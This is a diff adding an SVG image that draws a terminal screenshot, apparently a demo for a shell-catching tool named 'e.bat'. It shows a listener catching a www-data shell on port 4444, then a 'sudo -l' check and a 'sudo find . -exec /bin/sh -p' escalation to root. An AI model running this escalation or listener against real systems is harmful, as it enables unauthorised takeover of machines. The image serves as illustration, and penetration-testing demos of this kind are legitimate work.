@@ -1,0 +1,49 @@
+<svg xmlns="http://www.w3.org/2000/svg" width="1200" height="520" viewBox="0 0 1200 520">
+  <defs>
+    <linearGradient id="termbg" x1="0" y1="0" x2="0" y2="1">
+      <stop offset="0" stop-color="#1d2327"/>
+      <stop offset="1" stop-color="#272e33"/>
+    </linearGradient>
+    <linearGradient id="green" x1="0" y1="0" x2="1" y2="0">
+      <stop offset="0" stop-color="#a7c080"/>
+      <stop offset="1" stop-color="#83c092"/>
+    </linearGradient>
+  </defs>
+
+  <rect width="1200" height="520" fill="url(#termbg)"/>
+  <rect x="0" y="0" width="1200" height="42" fill="#323c41"/>
+  <circle cx="28" cy="21" r="7" fill="#e67e80"/>
+  <circle cx="52" cy="21" r="7" fill="#dbbc7f"/>
+  <circle cx="76" cy="21" r="7" fill="#a7c080"/>
+  <text x="104" y="27" font-family="JetBrains Mono, Menlo, monospace" font-size="14" fill="#859289">e.bat — b1tfilder@archlinux: ~</text>
+
+  <g font-family="JetBrains Mono, Menlo, monospace" font-size="17">
+    <text x="40" y="92" fill="#a7c080">e.bat$ </text>
+    <text x="112" y="92" fill="#d3c6aa">catch 4444</text>
+
+    <text x="40" y="128" fill="#a7c080">e.bat$ </text>
+    <text x="112" y="128" fill="#d3c6aa">sh1</text>
+    <text x="40" y="160" fill="#859289">[*] attached sh1 (Ctrl+G detach)</text>
+
+    <text x="40" y="200" fill="#83c092">www-data@osboxes:/home/www-data$ </text>
+    <text x="470" y="200" fill="#d3c6aa">id</text>
+    <text x="40" y="232" fill="#d3c6aa">uid=33(www-data) gid=33(www-data) groups=33(www-data)</text>
+
+    <text x="40" y="272" fill="#83c092">www-data@osboxes:/home/www-data$ </text>
+    <text x="470" y="272" fill="#d3c6aa">sudo -l</text>
+    <text x="40" y="304" fill="#d3c6aa">User www-data may run the following commands:</text>
+    <text x="40" y="336" fill="#dbbc7f">    (root) NOPASSWD: /usr/bin/find</text>
+
+    <text x="40" y="376" fill="#83c092">www-data@osboxes:/home/www-data$ </text>
+    <text x="470" y="376" fill="#d3c6aa">sudo find . -exec /bin/sh -p \;</text>
+
+    <text x="40" y="416" fill="#e67e80"># </text>
+    <text x="64" y="416" fill="#d3c6aa">id</text>
+    <text x="40" y="448" fill="#e67e80">uid=0(root) gid=0(root) groups=0(root)</text>
+
+    <text x="40" y="488" fill="#a7c080">e.bat$ </text>
+    <rect x="112" y="474" width="10" height="18" fill="#a7c080"/>
+  </g>
+
+  <rect x="0" y="514" width="1200" height="6" fill="url(#green)"/>
+</svg>
